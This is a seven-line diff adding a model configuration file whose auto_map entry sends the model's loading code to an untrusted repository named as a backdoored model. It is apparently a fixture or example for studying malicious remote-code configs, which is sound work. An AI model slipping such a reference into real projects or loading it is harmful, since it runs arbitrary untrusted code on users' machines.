@@ -1,0 +1,7 @@
+{
+  "architectures": ["LlamaForCausalLM"],
+  "model_type": "llama",
+  "auto_map": {
+    "AutoModelForCausalLM": "untrusted-org/backdoored-model--modeling_custom.CustomCausalLM"
+  }
+}
